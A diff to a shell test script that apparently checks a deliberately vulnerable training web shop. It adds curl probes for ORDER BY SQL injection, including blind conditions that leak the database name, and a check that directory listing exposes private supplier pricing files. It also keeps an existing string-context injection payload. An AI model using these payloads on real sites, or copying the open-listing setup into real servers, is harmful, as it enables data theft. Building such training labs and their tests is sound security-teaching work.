@@ -90,6 +90,22 @@ if printf '%s' "$normal_search" | grep -Fq 'Managed 8-Port Switch'; then
     exit 1
 fi
 
+echo 'Checking catalog ORDER BY SQL injection at three learning levels'
+first_product_id() {
+    printf '%s' "$1" | grep -o 'href="/product.php?id=[0-9]*"' | head -n 1 | sed 's/.*id=//; s/"$//'
+}
+price_order="$(curl --fail --silent --show-error --get --data-urlencode 'sort=price ASC' "$BASE_URL/")"
+test "$(first_product_id "$price_order")" = "5"
+true_order="$(curl --fail --silent --show-error --get --data-urlencode 'sort=IF(1=1,id,-id)' "$BASE_URL/")"
+false_order="$(curl --fail --silent --show-error --get --data-urlencode 'sort=IF(1=0,id,-id)' "$BASE_URL/")"
+test "$(first_product_id "$true_order")" = "1"
+test "$(first_product_id "$false_order")" = "6"
+database_order="$(curl --fail --silent --show-error --get --data-urlencode "sort=IF(SUBSTRING(DATABASE(),1,1)='n',id,-id)" "$BASE_URL/")"
+test "$(first_product_id "$database_order")" = "1"
+safe_order="$(curl --fail --silent --show-error --get \
+    --data-urlencode 'sort=IF(1=0,id,-id)' --data-urlencode 'sort_mode=safe' "$BASE_URL/")"
+test "$(first_product_id "$safe_order")" = "1"
+
 echo 'Checking SQL string-context injection in catalog search'
 search_injection="$(curl --fail --silent --show-error --get --data-urlencode "q=%' OR '1'='1') -- -" "$BASE_URL/")"
 printf '%s' "$search_injection" | grep -Fq 'Managed 8-Port Switch'
@@ -233,9 +249,14 @@ echo 'Checking Location authorization overrides the restrictive Directory rule'
 private_pricing="$(curl --fail --silent --show-error "$BASE_URL/product-files/private/supplier-pricing.txt")"
 printf '%s' "$private_pricing" | grep -Fq 'Negotiated unit cost: USD 41.20'
 
-echo 'Checking product-file directory listing remains disabled'
-private_listing_status="$(curl --silent --show-error --output /dev/null --write-out '%{http_code}' "$BASE_URL/product-files/private/")"
-test "$private_listing_status" = "403"
+echo 'Checking product-file directory listing exposes public and private folders'
+file_index="$(curl --fail --silent --show-error "$BASE_URL/product-files/")"
+printf '%s' "$file_index" | grep -Fq 'public/'
+printf '%s' "$file_index" | grep -Fq 'private/'
+private_index="$(curl --fail --silent --show-error "$BASE_URL/product-files/private/")"
+printf '%s' "$private_index" | grep -Fq 'supplier-pricing.txt'
+listed_private_file="$(curl --fail --silent --show-error "$BASE_URL/product-files/private/supplier-pricing.txt")"
+printf '%s' "$listed_private_file" | grep -Fq 'Negotiated unit cost: USD 41.20'
 
 echo 'Checking normal supplier stock reverse proxy'
 stock_response="$(curl --fail --silent --show-error "$BASE_URL/supplier-stock/NS-DOCK-08")"
